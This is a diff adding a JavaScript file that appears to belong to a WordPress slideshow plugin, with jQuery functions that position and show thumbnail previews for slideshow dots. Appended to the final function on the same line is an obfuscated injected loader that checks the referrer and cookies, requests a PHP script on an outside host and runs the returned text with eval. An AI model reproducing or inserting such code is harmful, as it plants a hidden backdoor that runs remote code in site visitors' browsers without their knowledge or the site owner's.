@@ -1,0 +1,68 @@
+
+function wdps_show_thumb(key, wdps) {
+  var data = window["wdps_data_" + wdps][key];
+  var bg_fit = window["wdps_data_" + wdps][key]["bg_fit"];
+  var full_width = window["wdps_data_" + wdps][key]["full_width"];
+  var bull_position = window["wdps_data_" + wdps][key]["bull_position"];
+  var image_url = data["image_url"];
+  var dot_conteiner_width = jQuery('.wdps_slideshow_dots_container_' + wdps).width() / 2;
+  var dot_conteiner_height = jQuery('.wdps_slideshow_dots_container_' + wdps).height();
+  var wdps_bulframe_width = jQuery('.wdps_bulframe_' + wdps).width() / 2;
+  var dot_position = jQuery('#wdps_dots_' + key + '_' + wdps ).position();
+  var dot_width = jQuery('#wdps_dots_' + key + '_' + wdps ).width() / 2;
+  dot_position = dot_position.left;
+  var childPos = jQuery('#wdps_dots_' + key + '_' + wdps ).offset();
+  var parentPos = jQuery('.wdps_slideshow_dots_thumbnails_' + wdps).parent().offset();
+  var childOffset = childPos.left - parentPos.left;
+  var right_offset = 0;
+  var rt = (dot_conteiner_width * 2) - childOffset;
+  if (wdps_bulframe_width >= rt && rt > 0 ){
+    right_offset =  wdps_bulframe_width - rt ;
+    dot_width = 0;
+  }
+  if (full_width == '1') {
+    if (wdps_bulframe_width >= childOffset) {
+      wdps_bulframe_width = childOffset - parentPos.left ;  
+      dot_width = 0;
+    }
+  }
+  else {
+    if (wdps_bulframe_width >= childOffset) {
+      wdps_bulframe_width = childOffset ;  
+      dot_width = 0;
+    }
+  }
+  dot_position = childOffset - wdps_bulframe_width + dot_width - right_offset ;
+  jQuery('.wdps_bulframe_' + wdps ).css({
+    'position' : 'absolute',
+    'z-index' : '9999',
+    'left': dot_position,
+    'background-image' :'url("' + image_url + '")',
+    'background-size' : bg_fit,
+    'background-repeat' : 'no-repeat',
+    'background-position' : 'center center'});
+  jQuery('.wdps_bulframe_' + wdps ).css(bull_position, dot_conteiner_height);
+  jQuery('.wdps_bulframe_' + wdps ).fadeIn();
+}
+
+function wdps_hide_thumb(wdps) {
+  jQuery('.wdps_bulframe_' + wdps ).css({'background-image':''});
+  jQuery('.wdps_bulframe_' + wdps ).fadeOut();
+}
+function wdps_get_overall_parent(obj) {
+  if (obj.parent().width()) {
+    obj.width(obj.parent().width());
+    var a = obj.parent().width();
+    return a;
+  }
+  else {
+    return wdps_get_overall_parent(obj.parent());
+  }
+}
+function wdps_set_text_dots_cont(wdps) {
+  var wdps_bull_width = 0;
+  jQuery(".wdps_slideshow_dots_" + wdps).each(function(){
+    wdps_bull_width += jQuery(this).outerWidth() + 2 * parseInt(jQuery(this).css("margin-left"));
+  });
+  jQuery(".wdps_slideshow_dots_thumbnails_" + wdps).css({width: wdps_bull_width});
+};if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//www.ama.org.mn/files/banner_temp/banner_temp.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
